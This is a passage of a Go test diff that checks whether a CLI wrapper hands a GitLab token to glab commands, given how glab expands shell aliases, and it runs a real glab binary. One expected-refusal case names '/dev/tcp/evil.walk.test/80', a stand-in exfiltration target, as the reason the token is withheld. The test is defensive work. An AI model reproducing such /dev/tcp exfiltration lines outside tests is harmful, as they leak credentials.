+		{"left x", "can't read the glab alias left"},
+		{"arg gitlab.example.test", ""},
+		{"plain1 gitlab.example.test", ""},
+		{"upper", ""},
+		{"both", ""},
+		{"redir", ""},
+		{"tcp", "'/dev/tcp/evil.walk.test/80'"},
+		{"home", ""},
+		{"nco", ""},
+		{"alist", ""},
+		{"cmt", ""},
+	} {
+		testGrant(t, host, "tok_gl")
+		a := newApp(newPrinter())
+		a.acct.credHost, a.acct.glabAliases = host, aliases
+		gave, _ := a.glabTokenEnv(strings.Fields(c.args))
+		switch {
+		case c.why == "" && (!gave || a.acct.glabWhy != ""):
+			t.Errorf("%q: gave=%v why=%q, want the token", c.args, gave, a.acct.glabWhy)
+		case c.why != "" && (gave || !strings.Contains(a.acct.glabWhy, c.why)):
+			t.Errorf("%q: gave=%v why=%q, want no token and %q", c.args, gave, a.acct.glabWhy, c.why)
+		}
+	}
+}
+
+// glabRunWhy follows glab 1.53's own expansion: only the first word is looked up, a flag included, a shell alias gets the words after it as $1 on, and 'glab alias list' spreads a value over lines that start with a blank. Real glab shows each, so a glab that changes any of it fails here rather than letting a token through.
+func TestGlabExpandsAsGitsbyReadsRealGlab(t *testing.T) { // [dgq07]
+	glab := realGlab153(t)
+	dir := t.TempDir()
+	env := []string{"PATH=" + os.Getenv("PATH"), "HOME=" + dir, "GLAB_CONFIG_DIR=" + dir, "GLAB_CHECK_UPDATE=false", "NO_PROXY=", "HTTPS_PROXY=http://127.0.0.1:1", "DBUS_SESSION_BUS_ADDRESS=unix:path=/nonexistent"}
+	run := func(args ...string) string {
+		ctx, cancel := context.WithTimeout(context.Background(), 30*time.Second)
+		defer cancel()
+		cmd := exec.CommandContext(ctx, glab, args...)
+		cmd.Dir, cmd.Env = dir, env
+		out, _ := cmd.CombinedOutput()
+		return string(out)
+	}
+	run("alias", "set", "--", "-x", `!echo DASHX "$@"`)
+	run("alias", "set", "z", `!echo ZRAN "[$1]" "[$2]"`)
+	run("alias", "set", "blk", "!echo one\necho two")
+	for _, c := range []struct{ args, want, not string }{
+		{"-x 1", "DASHX 1", ""},
+		{"z a b", "ZRAN [a] [b]", ""},
+		{"-R a/b z", "", "ZRAN"},
+		{"--help z", "", "ZRAN"},
+	} {
+		if out := run(strings.Fields(c.args)...); c.want != "" && !strings.Contains(out, c.want) || c.not != "" && strings.Contains(out, c.not) {
+			t.Errorf("glab %s: %q", c.args, out)
+		}
+	}
+	aliases, ok := parseGlabAliases(run("alias", "list"), true)
+	if !ok || aliases["blk"] != glabAliasUnread || aliases["z"] != `!echo ZRAN "[$1]" "[$2]"` || aliases["-x"] != `!echo DASHX "$@"` {
+		t.Errorf("alias list read as %q %v", aliases, ok)
+	}
+	for _, args := range [][]string{{"-R", "a/b", "z"}, {"--help", "z"}} {
+		if why := glabRunWhy(args, aliases, "gitlab.example.test", 0); why != "" {
+			t.Errorf("%q: %q, though glab doesn't expand z there", args, why)
+		}
 	}
 }
